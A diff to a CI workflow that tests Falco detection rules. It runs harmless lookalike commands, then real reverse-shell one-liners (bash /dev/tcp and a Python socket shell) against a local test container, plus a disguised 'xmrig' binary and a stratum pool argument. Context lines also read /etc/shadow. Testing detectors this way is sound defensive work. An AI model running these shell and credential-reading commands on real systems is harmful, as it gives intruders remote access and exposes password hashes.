@@ -42,7 +42,34 @@ jobs:
           docker exec falco-db pg_isready >/dev/null || true
           docker exec falco-db perl -e 'open F, "/etc/shadow"; <F>'
           docker exec falco-db sh -c 'cp /bin/cat /tmp/pg_isready; /tmp/pg_isready /etc/shadow' >/dev/null
+          # Ordinary things that look a little like a break-in, then the real ones.
+          docker run -d --name falco-far --entrypoint python python:3.12-slim -c "
+          import socket, time
+          s = socket.create_server(('0.0.0.0', 8888))
+          while True:
+              c, _ = s.accept(); c.sendall(b'exit\n'); time.sleep(0.3); c.close()" >/dev/null
+          docker run -d --name falco-app --entrypoint sleep python:3.12-slim 120 >/dev/null
           sleep 5
+          far="$(docker inspect -f '{{.NetworkSettings.Networks.bridge.IPAddress}}' falco-far)"
+          app() { timeout 10 docker exec falco-app "$@" >/dev/null 2>&1 || true; }
+          app bash -c "</dev/tcp/$far/8888; : >/dev/tcp/$far/8888"
+          app sh -c 'echo hello | sh -c cat; ls | sort'
+          app grep -r stratum+tcp://pool.example /etc/hosts
+          app timeout 5 sh -c ': stratum+tcp://pool.example'
+          app python -c "import socket; socket.create_connection(('$far', 8888)).recv(9)"
+          sleep 5
+          urgent() { dc logs --no-color falco | grep -c "\"rule\":\"$1\"" || true; }
+          echo "ordinary use: $(urgent sent_c_012_reverse_shell) shell, $(urgent sent_c_011_miner) miner"
+          [ "$(urgent sent_c_012_reverse_shell)$(urgent sent_c_011_miner)" = 00 ]
+          app bash -c "bash -i >& /dev/tcp/$far/8888 0>&1"
+          app python -c "import socket, os, subprocess as p; s = socket.create_connection(('$far', 8888)); [os.dup2(s.fileno(), i) for i in (0, 1, 2)]; p.call(['/bin/sh'])"
+          app cp /bin/true /tmp/xmrig
+          app /tmp/xmrig
+          app /bin/true -o stratum+tcp://pool.example:3333
+          sleep 5
+          echo "break-in: $(urgent sent_c_012_reverse_shell) shell, $(urgent sent_c_011_miner) miner"
+          [ "$(urgent sent_c_012_reverse_shell)$(urgent sent_c_011_miner)" = 22 ]
+          dc logs --no-color falco | grep sent_c_012 | grep -q "\"hostname\":\"$(hostname)\""
           dc logs --no-color falco | grep -vE 'INFO|├|└' | cut -c1-900 | tail -30
           dc logs --no-color falcosidekick | tail -10
           [ "$state" = "running restarts=0" ]
